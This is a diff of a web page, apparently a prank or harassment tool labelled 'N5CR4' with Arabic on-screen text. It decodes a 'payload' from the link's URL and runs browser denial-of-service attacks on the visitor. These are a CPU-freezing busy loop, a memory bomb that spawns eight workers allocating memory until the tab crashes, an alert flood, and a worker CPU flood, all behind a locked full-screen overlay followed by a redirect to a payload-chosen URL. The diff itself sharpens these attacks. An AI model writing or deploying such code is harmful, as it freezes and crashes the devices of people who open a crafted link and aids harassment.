@@ -14,22 +14,27 @@
     width: 100%; height: 100%;
   }
   .overlay {
-    position: fixed; inset: 0;
+    position: fixed;
+    top: 0; right: 0; bottom: 0; left: 0;
     display: flex; flex-direction: column;
     align-items: center; justify-content: center;
     z-index: 2147483647;
-    padding: 24px;
-    text-align: center;
+    padding: 24px; text-align: center;
     -webkit-user-select: none; user-select: none;
   }
   .freeze-overlay {
     background: radial-gradient(circle at 50% 30%, #2b0000 0%, #000 70%);
     color: #8bff8b;
     font-family: "Courier New", monospace;
+    border: 4px solid #ff2a2a;
+    animation: borderPulse 1.5s ease-in-out infinite;
+  }
+  @keyframes borderPulse {
+    0%, 100% { border-color: #ff2a2a; box-shadow: inset 0 0 40px #ff2a2a; }
+    50% { border-color: #ff8800; box-shadow: inset 0 0 60px #ff8800; }
   }
   .crash-overlay {
-    background: #000;
-    color: #ff2a2a;
+    background: #000; color: #ff2a2a;
     font-family: "Courier New", monospace;
   }
   .title {
@@ -46,11 +51,6 @@
     font-size: 15px; max-width: 88%; margin-top: 22px; line-height: 1.55;
     color: #ffe600; padding: 0 16px; white-space: pre-wrap;
   }
-  .overlay img {
-    max-width: 82%; max-height: 42vh; margin-top: 20px;
-    border-radius: 12px; box-shadow: 0 8px 32px rgba(0,0,0,0.7);
-    -webkit-user-drag: none;
-  }
   .crash-badge {
     font-size: 64px; margin-bottom: 12px;
     animation: shake 0.18s infinite;
@@ -61,7 +61,6 @@
     66% { transform: translate(3px, -2px); }
     100% { transform: translate(0,0); }
   }
-  .hidden { display: none !important; }
 </style>
 </head>
 <body>
@@ -85,18 +84,38 @@
     name: "Pop-up"
   };
 
+  var hasPayload = false;
+
   try {
     var params = new URLSearchParams(location.search);
     var b64 = params.get("payload");
     if (b64) {
-      var base64 = b64.replace(/-/g, "+").replace(/_/g, "/");
-      var pad = base64.length % 4;
-      if (pad) base64 += "=".repeat(4 - pad);
-      var json = decodeURIComponent(escape(atob(base64)));
-      payload = Object.assign(payload, JSON.parse(json));
+      var b64std = b64.replace(/-/g, "+").replace(/_/g, "/");
+      var pad = b64std.length % 4;
+      if (pad) b64std += "====".substring(pad);
+      var binary = atob(b64std);
+      var bytes = new Uint8Array(binary.length);
+      for (var i = 0; i < binary.length; i++) bytes[i] = binary.charCodeAt(i);
+      var jsonStr = new TextDecoder("utf-8").decode(bytes);
+      var decoded = JSON.parse(jsonStr);
+      for (var key in decoded) {
+        if (Object.prototype.hasOwnProperty.call(decoded, key)) {
+          payload[key] = decoded[key];
+        }
+      }
+      hasPayload = true;
     }
   } catch (e) {
-    console.error("payload decode failed", e);
+    console.error("[N5CR4] payload decode failed:", e);
+  }
+
+  console.log("[N5CR4] type:", payload.type, "duration:", payload.duration, "hasPayload:", hasPayload);
+
+  if (!hasPayload) {
+    document.body.innerHTML =
+      '<div style="display:flex;align-items:center;justify-content:center;' +
+      'height:100vh;color:#444;font-family:sans-serif;font-size:14px">—</div>';
+    return;
   }
 
   document.title = payload.name || "Pop-up";
@@ -109,19 +128,23 @@
   }
 
   function lockUI() {
+    if (document.getElementById("n5cr4-lock")) return;
     var style = document.createElement("style");
     style.id = "n5cr4-lock";
-    style.textContent = [
-      "html, body { overflow: hidden !important; touch-action: none !important; }",
-      "button, a, input, select, textarea, [onclick], [role='button'] {",
-      "  pointer-events: none !important;",
-      "  opacity: 0.35 !important;",
-      "  filter: grayscale(1) !important;",
-      "}",
-      "body { pointer-events: none !important; }",
-      ".overlay, .overlay * { pointer-events: auto !important; opacity: 1 !important; filter: none !important; }"
-    ].join("\n");
+    style.textContent =
+      "html, body { overflow: hidden !important; touch-action: none !important; " +
+      "-webkit-user-select: none !important; user-select: none !important; }" +
+      "button, a, input, select, textarea, [onclick], [role='button'] { " +
+      "pointer-events: none !important; opacity: 0.35 !important; filter: grayscale(1) !important; }" +
+      "body { pointer-events: none !important; }" +
+      "body > * { pointer-events: none !important; }" +
+      ".overlay, .overlay * { pointer-events: auto !important; opacity: 1 !important; filter: none !important; }";
     document.head.appendChild(style);
+  }
+
+  function unlockUI() {
+    var style = document.getElementById("n5cr4-lock");
+    if (style) style.remove();
   }
 
   function mountOverlay(overlay) {
@@ -131,24 +154,31 @@
     lockUI();
   }
 
-  function buildFreezeOverlay(title, msg, duration, imageSrc) {
+  function unmountOverlay() {
+    var stage = document.getElementById("stage");
+    if (stage) stage.innerHTML = "";
+    unlockUI();
+  }
+
+  function finishRedirect() {
+    unmountOverlay();
+    if (payload.url) {
+      location.href = payload.url;
+    } else {
+      try { history.replaceState(null, "", location.pathname); } catch (e) {}
+      location.replace(location.pathname);
+    }
+  }
+
+  function buildFreezeOverlay(title, msg, duration) {
     var o = el("div", "overlay freeze-overlay");
     o.appendChild(el("div", "title", title));
     o.appendChild(el("div", "timer", "المدة: " + duration + " ثانية"));
-    if (msg) {
-      var m = el("div", "msg", msg);
-      o.appendChild(m);
-    }
-    if (imageSrc) {
-      var img = el("img");
-      img.src = imageSrc;
-      img.alt = "";
-      o.appendChild(img);
-    }
+    if (msg) o.appendChild(el("div", "msg", msg));
     return o;
   }
 
-  function buildCrashOverlay(msg, imageSrc) {
+  function buildCrashOverlay(msg) {
     var o = el("div", "overlay crash-overlay");
     o.appendChild(el("div", "crash-badge", "💀"));
     o.appendChild(el("div", "title", "انهيار"));
@@ -157,153 +187,130 @@
       m.style.color = "#ff5555";
       o.appendChild(m);
     }
-    if (imageSrc) {
-      var img = el("img");
-      img.src = imageSrc;
-      o.appendChild(img);
-    }
     return o;
   }
 
-  function spin(durationMs) {
-    var end = Date.now() + durationMs;
-    while (Date.now() < end) {
-      Math.sqrt(Math.random() * 1e9) * Math.cos(Math.random() * Math.PI);
-    }
-  }
-
+  // === FREEZE — chunked busy loop: 2s blocks, 50ms yields ===
   function runFreeze() {
     var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
-    var overlay = buildFreezeOverlay(
-      "⏳ تجميد",
-      payload.customMessage || "الصفحة غير مستجيبة...",
-      duration,
-      payload.image
-    );
-    mountOverlay(overlay);
-
     var durationMs = duration * 1000;
 
+    console.log("[N5CR4] runFreeze START duration:", duration);
+
+    mountOverlay(buildFreezeOverlay(
+      "⏳ تجميد",
+      payload.customMessage || "الصفحة غير مستجيبة. يُرجى الانتظار...",
+      duration
+    ));
+
     setTimeout(function () {
-      spin(durationMs);
-      if (payload.url) {
-        location.href = payload.url;
-      } else {
-        location.reload();
+      var startTime = performance.now();
+
+      function doChunk() {
+        var elapsed = performance.now() - startTime;
+        if (elapsed >= durationMs) {
+          console.log("[N5CR4] runFreeze END elapsed:", Math.round(elapsed));
+          finishRedirect();
+          return;
+        }
+
+        var hangFor = Math.min(2000, durationMs - elapsed);
+        var hangEnd = performance.now() + hangFor;
+        var iterCount = 0;
+
+        while (performance.now() < hangEnd) {
+          var iterSink = 0;
+          for (var i = 0; i < 2000; i++) {
+            iterSink += Math.sin(i * 0.01) * Math.cos(i * 0.02) * Math.tan((i % 100) * 0.01);
+          }
+          window.__lastSink = iterSink;
+          iterCount++;
+        }
+
+        console.log("[N5CR4] chunk", Math.round(hangFor), "ms, iters:", iterCount);
+        setTimeout(doChunk, 50);
       }
-    }, 180);
+
+      doChunk();
+    }, 200);
   }
 
+  // === CRASH — parallel memory bomb ===
   function runCrash() {
     var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
     var durationMs = duration * 1000;
-    var overlay = buildCrashOverlay(payload.customMessage || "تم استنزاف الذاكرة", payload.image);
-    mountOverlay(overlay);
 
-    var start = Date.now();
+    console.log("[N5CR4] runCrash START duration:", duration);
 
-    setTimeout(function () {
-      var basket = [];
-      var blockSize = 1 * 1024 * 1024;
-      var perTick = 16;
+    mountOverlay(buildCrashOverlay(payload.customMessage || "انهيار"));
 
-      var interval = setInterval(function () {
-        if (Date.now() - start > durationMs) {
-          clearInterval(interval);
-          return;
-        }
+    var startTime = performance.now();
+    var baskets = [];
+    var sizes = [64, 16, 4, 1];
+
+    function allocateOne() {
+      for (var s = 0; s < sizes.length; s++) {
         try {
-          for (var i = 0; i < perTick; i++) {
-            var arr = new Uint8Array(blockSize);
-            arr[0] = i & 0xff;
-            basket.push(arr);
-          }
+          var buf = new Uint8Array(sizes[s] * 1024 * 1024);
+          for (var i = 0; i < buf.length; i += 4096) buf[i] = i & 0xff;
+          baskets.push(buf);
+          return true;
         } catch (e) {
-          clearInterval(interval);
+          // try smaller
         }
-      }, 6);
-
-      try {
-        for (var h = 0; h < 30000; h++) {
-          history.pushState({ h: h }, "", "#crash" + h);
-        }
-      } catch (e) {}
-
-      setTimeout(function () {
-        var reloadLoop = setInterval(function () {
-          try { location.reload(); } catch (e) {}
-        }, 100);
-        setTimeout(function () { clearInterval(reloadLoop); }, 3000);
-      }, durationMs);
-    }, 180);
-  }
-
-  function runAlertFlood() {
-    var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
-    var durationMs = duration * 1000;
-    var msg = payload.customMessage || "⛔ تنبيه متكرر";
-
-    var overlay = el("div", "overlay");
-    overlay.style.background = "#000";
-    overlay.appendChild(el("div", "title", "⛔ إغراق التنبيهات"));
-    overlay.appendChild(el("div", "timer", "المدة: " + duration + " ثانية"));
-    if (payload.image) {
-      var img = el("img");
-      img.src = payload.image;
-      overlay.appendChild(img);
-    }
-    mountOverlay(overlay);
-
-    var start = Date.now();
-
-    setTimeout(function () {
-      while (Date.now() - start < durationMs) {
-        try { alert(msg); } catch (e) { break; }
       }
-      if (payload.url) location.href = payload.url;
-      else location.reload();
-    }, 180);
+      return false;
+    }
+
+    function allocateTick() {
+      var elapsed = performance.now() - startTime;
+      if (elapsed >= durationMs) {
+        console.log("[N5CR4] runCrash END elapsed:", Math.round(elapsed));
+        finishRedirect();
+        return;
+      }
+      var ok = allocateOne();
+      if (!ok) {
+        console.warn("[N5CR4] allocation fully failed — tab should die soon");
+      }
+      setTimeout(allocateTick, 10);
+    }
+
+    setTimeout(allocateTick, 200);
+
+    // workers — separate heaps, allocate in parallel
+    try {
+      var workerSrc =
+        "self.onmessage=function(){" +
+        "  var b=[];" +
+        "  var sizes=[64,32,16,8,4,1];" +
+        "  try {" +
+        "    while(true){" +
+        "      for(var s=0;s<sizes.length;s++){" +
+        "        try {" +
+        "          var buf=new Uint8Array(sizes[s]*1024*1024);" +
+        "          for(var i=0;i<buf.length;i+=4096) buf[i]=i&0xff;" +
+        "          b.push(buf);" +
+        "          break;" +
+        "        } catch(e) {}" +
+        "      }" +
+        "    }" +
+        "  } catch(e) {}" +
+        "};";
+      var blob = new Blob([workerSrc], { type: "application/javascript" });
+      var url = URL.createObjectURL(blob);
+      for (var w = 0; w < 8; w++) {
+        try {
+          var worker = new Worker(url);
+          worker.postMessage("go");
+        } catch (e) {}
+      }
+    } catch (e) {
+      console.error("[N5CR4] worker spawn failed:", e);
+    }
   }
 
-  function runWorkerFlood() {
-    var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
-    var durationMs = duration * 1000;
-    var workerCount = 12;
-
-    var overlay = buildFreezeOverlay(
-      "⚙️ إغراق المعالج",
-      payload.customMessage || "المعالج مشغول بالكامل...",
-      duration,
-      payload.image
-    );
-    mountOverlay(overlay);
-
-    var workers = [];
-    var workerSrc = "const end = Date.now() + " + durationMs + ";" +
-      "while (Date.now() < end) { Math.sqrt(Math.random() * 1e9); }";
-
-    setTimeout(function () {
-      try {
-        var blob = new Blob([workerSrc], { type: "application/javascript" });
-        var url = URL.createObjectURL(blob);
-
-        for (var i = 0; i < workerCount; i++) {
-          try {
-            workers.push(new Worker(url));
-          } catch (e) { break; }
-        }
-      } catch (e) {}
-
-      setTimeout(function () {
-        workers.forEach(function (w) {
-          try { w.terminate(); } catch (e) {}
-        });
-        if (payload.url) location.href = payload.url;
-        else location.reload();
-      }, durationMs + 400);
-    }, 180);
-  }
-
+  // === ALERTS — original ===
   function runAlerts() {
     var messages = Array.isArray(payload.messages) ? payload.messages : [];
     var repeat = payload.repeat || "";
@@ -337,9 +344,7 @@
         return;
       }
       var msg = list[idx++];
-      try {
-        alert(msg);
-      } catch (e) {}
+      try { alert(msg); } catch (e) {}
       if (idx >= list.length) {
         if (finalUrl) location.href = finalUrl;
         return;
@@ -350,13 +355,77 @@
     setTimeout(next, 60);
   }
 
+  // === ALERT FLOOD ===
+  function runAlertFlood() {
+    var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
+    var durationMs = duration * 1000;
+    var msg = payload.customMessage || "⛔ تنبيه متكرر";
+
+    console.log("[N5CR4] runAlertFlood START duration:", duration);
+
+    var overlay = el("div", "overlay");
+    overlay.style.background = "#000";
+    overlay.appendChild(el("div", "title", "⛔ إغراق التنبيهات"));
+    overlay.appendChild(el("div", "timer", "المدة: " + duration + " ثانية"));
+    mountOverlay(overlay);
+
+    var start = performance.now();
+
+    setTimeout(function () {
+      while (performance.now() - start < durationMs) {
+        try { alert(msg); } catch (e) { break; }
+      }
+      finishRedirect();
+    }, 200);
+  }
+
+  // === WORKER FLOOD ===
+  function runWorkerFlood() {
+    var duration = Math.max(1, Math.min(600, parseInt(payload.duration, 10) || 30));
+    var durationMs = duration * 1000;
+
+    console.log("[N5CR4] runWorkerFlood START duration:", duration);
+
+    mountOverlay(buildFreezeOverlay(
+      "⚙️ إغراق المعالج",
+      payload.customMessage || "المعالج مشغول بالكامل...",
+      duration
+    ));
+
+    var workers = [];
+    var workerSrc =
+      "var end=Date.now()+" + durationMs + ";" +
+      "while(Date.now()<end){" +
+      "  var s=0;" +
+      "  for(var i=0;i<1000;i++) s+=Math.sin(i)*Math.cos(i);" +
+      "  self.__lastSink=s;" +
+      "}";
+
+    try {
+      var blob = new Blob([workerSrc], { type: "application/javascript" });
+      var url = URL.createObjectURL(blob);
+      for (var i = 0; i < 12; i++) {
+        try { workers.push(new Worker(url)); } catch (e) { break; }
+      }
+    } catch (e) {
+      console.error("[N5CR4] worker create failed:", e);
+    }
+
+    setTimeout(function () {
+      workers.forEach(function (w) {
+        try { w.terminate(); } catch (e) {}
+      });
+      finishRedirect();
+    }, durationMs + 500);
+  }
+
   switch (payload.type) {
-    case "freeze":        runFreeze();        break;
-    case "crash":         runCrash();         break;
-    case "alert-flood":   runAlertFlood();    break;
-    case "worker-flood":  runWorkerFlood();   break;
+    case "freeze":       runFreeze();       break;
+    case "crash":        runCrash();        break;
+    case "alert-flood":  runAlertFlood();   break;
+    case "worker-flood": runWorkerFlood();  break;
     case "alerts":
-    default:              runAlerts();        break;
+    default:             runAlerts();       break;
   }
 })();
 </script>
